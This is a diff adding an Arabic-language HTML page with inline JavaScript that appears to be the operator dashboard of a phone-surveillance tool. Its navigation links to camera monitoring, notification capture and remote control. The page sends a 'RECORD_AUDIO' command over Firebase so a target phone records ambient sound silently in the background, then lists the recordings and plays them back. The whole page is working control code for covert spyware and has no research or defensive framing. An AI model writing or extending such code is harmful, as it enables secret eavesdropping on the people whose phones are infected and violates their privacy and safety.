@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Matrix Console - الاستماع المحيطي</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+    <canvas id="matrixCanvas"></canvas>
+
+    <div class="app-container">
+        <header>
+            <h1>🎤 مسجل الصوت اللاسلكي // AMBIENT AUDIO CAPTURE</h1>
+            <div class="system-status">
+                <span>الميكروفون جاهز للاستقبال</span>
+                <div class="status-dot"></div>
+            </div>
+        </header>
+
+        <div class="nav-bar">
+            <a href="dashboard.html" class="nav-link">📱 ملخص الجهاز</a>
+            <a href="camera.html" class="nav-link">📷 مراقبة الكاميرا</a>
+            <a href="audio.html" class="nav-link active">🎤 مسجل الصوت</a>
+            <a href="notifications.html" class="nav-link">🔔 الإشعارات الواردة</a>
+            <a href="remote-control.html" class="nav-link">⚙️ تحكم متقدم</a>
+        </div>
+
+        <div class="grid-3" style="grid-template-columns: 1fr 2fr;">
+            <!-- Left inputs panel to trigger specific recordings -->
+            <div class="card">
+                <h2>🎧 تشغيل الميكروفون</h2>
+                <p style="font-size: 0.8rem; color: #00aa00; margin-bottom: 20px;">قم بإصدار أمر فوري لبدء تسجيل الصوت المحيط بالهاتف بشكل صامت تمامًا.</p>
+
+                <div class="form-group">
+                    <label>مدة التسجيل الصوتي</label>
+                    <select id="recordDurationSec" class="selector">
+                        <option value="15">⏳ 15 ثانية (سريع)</option>
+                        <option value="30" selected>⏳ 30 ثانية (طبيعي)</option>
+                        <option value="60">⏳ 60 ثانية (كامل)</option>
+                    </select>
+                </div>
+
+                <div style="display: flex; flex-direction: column; gap: 10px;">
+                    <button class="btn" onclick="startAudioRecord()">بدء التسجيل المحيطي</button>
+                    <button class="btn btn-danger" onclick="cancelAudioRecord()">إلغاء التسجيل النشط</button>
+                </div>
+
+                <div id="audioProgress" style="color: #39ff14; font-size: 0.85rem; margin-top: 15px; text-align: center; display: none;">
+                    🎤 جاري التسجيل بالخلفية صامتاً...
+                </div>
+            </div>
+
+            <!-- Right list panel displaying recorded historic database cells -->
+            <div class="card">
+                <h2>📋 قائمة التسجيلات المحملة // AUDIO LOGS</h2>
+                <p style="color: #00aa00; font-size: 0.8rem; margin-bottom: 15px;">انقر على المشغل المدمج لتصفح وسماع الأصوات المخزنة تاريخياً أو تحميلها.</p>
+
+                <div style="overflow-y: auto; max-height: 380px;">
+                    <table class="logs-table">
+                        <thead>
+                            <tr>
+                                <th>الملف الصوتي</th>
+                                <th>التاريخ والتوقيت</th>
+                                <th>التردد/المدة</th>
+                                <th>الاستماع للملف</th>
+                            </tr>
+                        </thead>
+                        <tbody id="audioRecordsBody">
+                            <tr>
+                                <td colspan="4" style="text-align: center; color: #008800; padding: 30px;">
+                                    جاري انتظار تنزيل وتصدير البيانات التاريخية...
+                                </td>
+                            </tr>
+                        </tbody>
+                    </table>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore-compat.js"></script>
+    <script src="matrix.js"></script>
+    <script src="firebase-config.js"></script>
+    <script src="app.js"></script>
+    <script>
+        window.addEventListener('load', () => {
+            window.verifyAuth();
+            
+            // Watch for historic database recordings cell updates
+            window.bindAudioLogs((audioLogs) => {
+                const body = document.getElementById('audioRecordsBody');
+                if (audioLogs.length === 0) {
+                    body.innerHTML = `<tr><td colspan="4" style="text-align: center; color: #008800; padding: 30px;">لا توجد تسجيلات صوتية متوفرة حالياً. اضغط على البدء لحزم الصوت.</td></tr>`;
+                    return;
+                }
+
+                body.innerHTML = audioLogs.map(audio => `
+                    <tr>
+                        <td>🔊 ${audio.fileName}</td>
+                        <td>${new Date(audio.timestamp).toLocaleString()}</td>
+                        <td><span class="tag-badge">${audio.durationSec} ثانية</span></td>
+                        <td>
+                            <audio controls style="max-width: 180px; height: 28px; outline: none; background: #000; border: 1px solid #00f000; border-radius: 4px;">
+                                <source src="${audio.url}" type="audio/3gpp">
+                                متصفحك لا يدعم مشغل الصوت.
+                            </audio>
+                        </td>
+                    </tr>
+                `).join('');
+            });
+        });
+
+        function startAudioRecord() {
+            const secs = document.getElementById('recordDurationSec').value;
+            window.sendRemoteCommand("RECORD_AUDIO", secs);
+            
+            const progress = document.getElementById('audioProgress');
+            progress.style.display = 'block';
+            progress.innerText = `🎤 تم إرسال أمر لتسجيل الصوت لمدة ${secs} ثانية...`;
+            
+            setTimeout(() => {
+                progress.innerText = "⏳ الهاتف يقوم بالتسجيل وإعداد حزم الصوت الآن بالخلفية...";
+            }, 2000);
+            
+            setTimeout(() => {
+                progress.style.display = 'none';
+            }, secs * 1000 + 5000);
+        }
+
+        function cancelAudioRecord() {
+            window.sendRemoteCommand("CANCEL_RECORDING");
+            document.getElementById('audioProgress').style.display = 'none';
+            alert("تم إرسال أمر إلغاء التسجيل.");
+        }
+    </script>
+</body>
+</html>
